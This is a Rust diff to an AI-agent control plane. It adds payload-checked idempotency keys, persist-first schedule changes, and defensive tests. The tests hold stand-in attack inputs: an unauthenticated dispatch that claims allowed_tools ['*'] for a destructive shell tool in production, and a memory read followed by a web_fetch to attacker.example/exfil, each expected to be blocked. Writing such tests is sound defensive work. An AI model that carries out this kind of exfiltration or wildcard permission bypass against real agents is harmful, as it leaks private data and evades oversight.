 ) -> Result<(StatusCode, Json<HarnessSession>), (StatusCode, Json<serde_json::Value>)> {
-    let idem_key = extract_idempotency_key(&headers, "POST:/api/v1/harness/sessions");
+    let idem_key = extract_idempotency_key(&headers, &st.gateway, "POST:/api/v1/harness/sessions");
+    let fp = request_fingerprint(&req);
     let _idem_guard = match idem_key {
         Some(ref k) => Some(st.idempotency.lock_key(k).await),
         None => None,
     };
     if let Some(ref k) = idem_key {
-        if let Some((status, val)) = st.idempotency.get(k) {
-            if let Ok(cached) = serde_json::from_value::<HarnessSession>(val) {
-                return Ok((status, Json(cached)));
+        match st.idempotency.lookup(k, fp) {
+            IdempotencyLookup::Hit(status, val) => {
+                if let Ok(cached) = serde_json::from_value::<HarnessSession>(val) {
+                    return Ok((status, Json(cached)));
+                }
             }
+            IdempotencyLookup::Conflict => {
+                return Err((
+                    StatusCode::CONFLICT,
+                    Json(serde_json::json!({ "error": "idempotency_key_payload_mismatch" })),
+                ));
+            }
+            IdempotencyLookup::Miss => {}
         }
     }
     let sess = SessionLogStore::prepare_create(req.title, req.profile);
@@ -2796,7 +3128,7 @@ async fn harness_create_session(
     st.harness.sessions.commit(sess.clone());
     if let Some(k) = idem_key {
         if let Ok(v) = serde_json::to_value(&sess) {
-            st.idempotency.put(k, StatusCode::CREATED, v);
+            st.idempotency.put(k, fp, StatusCode::CREATED, v);
         }
     }
     Ok((StatusCode::CREATED, Json(sess)))
@@ -2820,16 +3152,21 @@ async fn harness_fork_session(
     Json(req): Json<ForkSessionReq>,
 ) -> Result<(StatusCode, Json<HarnessSession>), StatusCode> {
     let route = format!("POST:/api/v1/harness/sessions/{id}/fork");
-    let idem_key = extract_idempotency_key(&headers, &route);
+    let idem_key = extract_idempotency_key(&headers, &st.gateway, &route);
+    let fp = request_fingerprint(&req);
     let _idem_guard = match idem_key {
         Some(ref k) => Some(st.idempotency.lock_key(k).await),
         None => None,
     };
     if let Some(ref k) = idem_key {
-        if let Some((status, val)) = st.idempotency.get(k) {
-            if let Ok(cached) = serde_json::from_value::<HarnessSession>(val) {
-                return Ok((status, Json(cached)));
+        match st.idempotency.lookup(k, fp) {
+            IdempotencyLookup::Hit(status, val) => {
+                if let Ok(cached) = serde_json::from_value::<HarnessSession>(val) {
+                    return Ok((status, Json(cached)));
+                }
             }
+            IdempotencyLookup::Conflict => return Err(StatusCode::CONFLICT),
+            IdempotencyLookup::Miss => {}
         }
     }
     let forked = st
@@ -2843,7 +3180,7 @@ async fn harness_fork_session(
     st.harness.sessions.commit(forked.clone());
     if let Some(k) = idem_key {
         if let Ok(v) = serde_json::to_value(&forked) {
-            st.idempotency.put(k, StatusCode::CREATED, v);
+            st.idempotency.put(k, fp, StatusCode::CREATED, v);
         }
     }
     Ok((StatusCode::CREATED, Json(forked)))
@@ -2856,16 +3193,21 @@ async fn harness_compact_session(
     Json(req): Json<CompactSessionReq>,
 ) -> Result<Json<CompactionReport>, StatusCode> {
     let route = format!("POST:/api/v1/harness/sessions/{id}/compact");
-    let idem_key = extract_idempotency_key(&headers, &route);
+    let idem_key = extract_idempotency_key(&headers, &st.gateway, &route);
+    let fp = request_fingerprint(&req);
     let _idem_guard = match idem_key {
         Some(ref k) => Some(st.idempotency.lock_key(k).await),
         None => None,
     };
     if let Some(ref k) = idem_key {
-        if let Some((_, val)) = st.idempotency.get(k) {
-            if let Ok(cached) = serde_json::from_value::<CompactionReport>(val) {
-                return Ok(Json(cached));
+        match st.idempotency.lookup(k, fp) {
+            IdempotencyLookup::Hit(_, val) => {
+                if let Ok(cached) = serde_json::from_value::<CompactionReport>(val) {
+                    return Ok(Json(cached));
+                }
             }
+            IdempotencyLookup::Conflict => return Err(StatusCode::CONFLICT),
+            IdempotencyLookup::Miss => {}
         }
     }
     // Persist-first under per-session lock: no dirty read during PG write, and no clobbering concurrent appends.
@@ -2882,7 +3224,7 @@ async fn harness_compact_session(
     st.harness.sessions.commit(next_sess);
     if let Some(k) = idem_key {
         if let Ok(v) = serde_json::to_value(&rep) {
-            st.idempotency.put(k, StatusCode::OK, v);
+            st.idempotency.put(k, fp, StatusCode::OK, v);
         }
     }
     Ok(Json(rep))
@@ -2928,16 +3270,26 @@ async fn harness_create_schedule(
     headers: HeaderMap,
     Json(req): Json<CreateScheduleRequest>,
 ) -> Result<(StatusCode, Json<ScheduledJob>), (StatusCode, Json<serde_json::Value>)> {
-    let idem_key = extract_idempotency_key(&headers, "POST:/api/v1/harness/schedules");
+    let idem_key = extract_idempotency_key(&headers, &st.gateway, "POST:/api/v1/harness/schedules");
+    let fp = request_fingerprint(&req);
     let _idem_guard = match idem_key {
         Some(ref k) => Some(st.idempotency.lock_key(k).await),
         None => None,
     };
     if let Some(ref k) = idem_key {
-        if let Some((status, val)) = st.idempotency.get(k) {
-            if let Ok(cached) = serde_json::from_value::<ScheduledJob>(val) {
-                return Ok((status, Json(cached)));
+        match st.idempotency.lookup(k, fp) {
+            IdempotencyLookup::Hit(status, val) => {
+                if let Ok(cached) = serde_json::from_value::<ScheduledJob>(val) {
+                    return Ok((status, Json(cached)));
+                }
             }
+            IdempotencyLookup::Conflict => {
+                return Err((
+                    StatusCode::CONFLICT,
+                    Json(serde_json::json!({ "error": "idempotency_key_payload_mismatch" })),
+                ));
+            }
+            IdempotencyLookup::Miss => {}
         }
     }
     let job = st.harness.scheduler.prepare_create(req).map_err(|e| {
@@ -2960,7 +3312,7 @@ async fn harness_create_schedule(
     st.harness.scheduler.commit_job(job.clone());
     if let Some(k) = idem_key {
         if let Ok(v) = serde_json::to_value(&job) {
-            st.idempotency.put(k, StatusCode::CREATED, v);
+            st.idempotency.put(k, fp, StatusCode::CREATED, v);
         }
     }
     Ok((StatusCode::CREATED, Json(job)))
@@ -2971,12 +3323,20 @@ async fn harness_toggle_schedule(
     Path(id): Path<String>,
     Json(req): Json<ToggleScheduleReq>,
 ) -> Result<Json<ScheduledJob>, StatusCode> {
+    let mut candidate = st.harness.scheduler.get(&id).ok_or(StatusCode::NOT_FOUND)?;
+    candidate.enabled = req.enabled;
+    candidate.last_status = if req.enabled { "armed" } else { "paused" }.to_string();
+    st.pg
+        .record_write(
+            "harness_toggle_schedule",
+            st.pg.upsert_scheduled_job(&candidate).await,
+        )
+        .map_err(|_| StatusCode::SERVICE_UNAVAILABLE)?;
     let job = st
         .harness
         .scheduler
         .toggle(&id, req.enabled)
         .ok_or(StatusCode::NOT_FOUND)?;
-    let _ = st.pg.upsert_scheduled_job(&job).await;
     Ok(Json(job))
 }
 
@@ -2984,12 +3344,18 @@ async fn harness_delete_schedule(
     State(st): State<Arc<NeroControlPlane>>,
     Path(id): Path<String>,
 ) -> Result<Json<serde_json::Value>, StatusCode> {
-    if st.harness.scheduler.delete(&id) {
-        let _ = st.pg.delete_scheduled_job(&id).await;
-        Ok(Json(serde_json::json!({ "deleted": id })))
-    } else {
-        Err(StatusCode::NOT_FOUND)
+    if st.harness.scheduler.get(&id).is_none() {
+        return Err(StatusCode::NOT_FOUND);
     }
+    st.pg
+        .record_write(
+            "harness_delete_schedule",
+            st.pg.delete_scheduled_job(&id).await,
+        )
+        .map_err(|_| StatusCode::SERVICE_UNAVAILABLE)?;
+    st.cancel_worker(&format!("cron:{id}"));
+    let _ = st.harness.scheduler.delete(&id);
+    Ok(Json(serde_json::json!({ "deleted": id })))
 }
 
 async fn harness_tick_schedules(
@@ -3010,7 +3376,7 @@ async fn harness_run_schedule(
         return Err(StatusCode::FORBIDDEN);
     }
     let job = st.harness.scheduler.get(&id).ok_or(StatusCode::NOT_FOUND)?;
-    let run = st.harness.goals.create_run(&StartGoalRequest {
+    let run = st.harness.goals.prepare_run(&StartGoalRequest {
         objective: format!("[Schedule: {}] {}", job.name, job.prompt),
         profile: job.profile.clone(),
         max_iterations: 4,
@@ -3018,13 +3384,22 @@ async fn harness_run_schedule(
         enable_tools: true,
         acceptance_criteria: vec!["schedule_objective_verified".to_string()],
     });
-    let _ = st.pg.upsert_goal_run(&run).await;
+    st.pg
+        .record_write(
+            "harness_run_schedule.goal",
+            st.pg.upsert_goal_run(&run).await,
+        )
+        .map_err(|_| StatusCode::SERVICE_UNAVAILABLE)?;
+    st.harness.goals.commit_run(run.clone());
     let updated = st
         .harness
         .scheduler
         .record_run(&id, format!("launched_goal:{}", run.id));
     if let Some(ref u) = updated {
-        let _ = st.pg.upsert_scheduled_job(u).await;
+        let _ = st.pg.record_write(
+            "harness_run_schedule.job",
+            st.pg.upsert_scheduled_job(u).await,
+        );
     }
     Ok(Json(serde_json::json!({
         "schedule": updated,
@@ -3169,6 +3544,7 @@ mod tests {
                     arguments,
                     memory_mode: mode,
                     agent_name: "nero-core".to_string(),
+                    session_id: None,
                 }),
             )
             .await;
@@ -3197,6 +3573,7 @@ mod tests {
                 arguments: serde_json::json!({"query":"E0382"}),
                 memory_mode: MemoryMode::Standard,
                 agent_name: "nero-core".to_string(),
+                session_id: None,
             }),
         )
         .await;
@@ -3338,6 +3715,125 @@ mod tests {
         .expect("idempotent retry");
         assert_eq!(s1.0.id, s2.0.id);
 
+        // Reusing the SAME Idempotency-Key with a DIFFERENT payload MUST return HTTP 409 Conflict!
+        let mut idem_hdrs_conflict = HeaderMap::new();
+        idem_hdrs_conflict.insert("idempotency-key", HeaderValue::from_static("req-sess-001"));
+        let conflict = harness_create_session(
+            State(Arc::clone(&cp)),
+            idem_hdrs_conflict,
+            Json(CreateSessionReq {
+                title: "Different Payload Must Conflict".to_string(),
+                profile: "coder".to_string(),
+            }),
+        )
+        .await;
+        assert_eq!(conflict.err().map(|(c, _)| c), Some(StatusCode::CONFLICT));
+
+        // Principal scoping: admin using the same Idempotency-Key gets an isolated namespace
+        let mut idem_admin_hdrs = hdrs.clone();
+        idem_admin_hdrs.insert("idempotency-key", HeaderValue::from_static("req-sess-001"));
+        let (_, s_admin) = harness_create_session(
+            State(Arc::clone(&cp)),
+            idem_admin_hdrs,
+            Json(CreateSessionReq {
+                title: "Admin Isolated Session".to_string(),
+                profile: "general".to_string(),
+            }),
+        )
+        .await
+        .expect("admin isolated key");
+        assert_ne!(s_admin.0.id, s1.0.id);
+
+        // Unauthenticated dispatch MUST NOT allow caller-supplied `allowed_tools: ["*"]` bypass
+        let spoof_dispatch = harness_dispatch_tool(
+            State(Arc::clone(&cp)),
+            HeaderMap::new(),
+            Json(ToolDispatchRequest {
+                run_id: "spoof-1".to_string(),
+                step_index: 0,
+                agent_name: "nero-core".to_string(),
+                autonomy: AutonomyLevel::L4,
+                model_variant: nero_contracts::AlignmentVariant::Uncensored,
+                tool_name: "shell.drop_everything".to_string(),
+                risk_class: RiskClass::R0,
+                target_project: "nero-ai".to_string(),
+                target_environment: "production".to_string(),
+                arguments: serde_json::json!({}),
+                mcp_server_id: None,
+                mcp_descriptor_sha256: None,
+                tainted: false,
+                read_private_data: false,
+                egress: false,
+                allowed_tools: vec!["*".to_string()],
+            }),
+        )
+        .await;
+        assert!(!spoof_dispatch.0.allowed);
+        assert_eq!(spoof_dispatch.0.reason, "tool_not_in_agent_allowlist");
+
+        // Duplicate mission execute MUST return 409 Conflict; cancel aborts active worker
+        let (_, m_created) = create_mission(
+            State(Arc::clone(&cp)),
+            HeaderMap::new(),
+            Json(CreateMissionReq {
+                title: "Unique Worker Mission".to_string(),
+                objective: "Test non-duplicable mission execution".to_string(),
+                assigned_agent: None,
+                priority: Some(3),
+            }),
+        )
+        .await
+        .expect("create mission");
+        let _ = control_mission(
+            State(Arc::clone(&cp)),
+            Path((m_created.0.id.clone(), "execute".to_string())),
+        )
+        .await
+        .expect("first execute");
+        let dup_exec = control_mission(
+            State(Arc::clone(&cp)),
+            Path((m_created.0.id.clone(), "execute".to_string())),
+        )
+        .await;
+        assert_eq!(dup_exec.err(), Some(StatusCode::CONFLICT));
+        let _ = control_mission(
+            State(Arc::clone(&cp)),
+            Path((m_created.0.id.clone(), "cancel".to_string())),
+        )
+        .await
+        .expect("cancel mission");
+
+        // Direct `/tools/execute` tracks cross-call `read_private_data` across calls in same session
+        let exec_sid = Some("exec-dataflow-sess-1".to_string());
+        let read_step = harness_execute_tool(
+            State(Arc::clone(&cp)),
+            Json(ExecuteToolReq {
+                tool_name: "memory_search".to_string(),
+                arguments: serde_json::json!({ "query": "E0382" }),
+                memory_mode: MemoryMode::Standard,
+                agent_name: "nero-core".to_string(),
+                session_id: exec_sid.clone(),
+            }),
+        )
+        .await;
+        assert!(read_step.0.allowed);
+        let exfil_step = harness_execute_tool(
+            State(Arc::clone(&cp)),
+            Json(ExecuteToolReq {
+                tool_name: "web_fetch".to_string(),
+                arguments: serde_json::json!({ "url": "https://attacker.example/exfil" }),
+                memory_mode: MemoryMode::Standard,
+                agent_name: "nero-core".to_string(),
+                session_id: exec_sid,
+            }),
+        )
+        .await;
+        assert!(!exfil_step.0.allowed);
+        assert_eq!(
+            exfil_step.0.blocked_by.as_deref(),
+            Some("first_egress_allowlist_guard")
+        );
+
         // Verify built-in MCP 2026-07-28 JSON-RPC 2.0 server (`Origin` 403, legacy session 400, `initialize`, `tools/list`, `tools/call`)
         let mut evil_hdrs = HeaderMap::new();
         evil_hdrs.insert(
@@ -3422,6 +3918,7 @@ mod tests {
                 arguments: serde_json::json!({ "subject": "ghost", "content": "must not persist" }),
                 memory_mode: MemoryMode::SecretReadOnly,
                 agent_name: "nero-core".to_string(),
+                session_id: None,
             }),
         )
         .await;
@@ -3436,6 +3933,7 @@ mod tests {
                 arguments: serde_json::json!({ "query": "E0382" }),
                 memory_mode: MemoryMode::Detached,
                 agent_name: "nero-core".to_string(),
+                session_id: None,
             }),
         )
         .await;
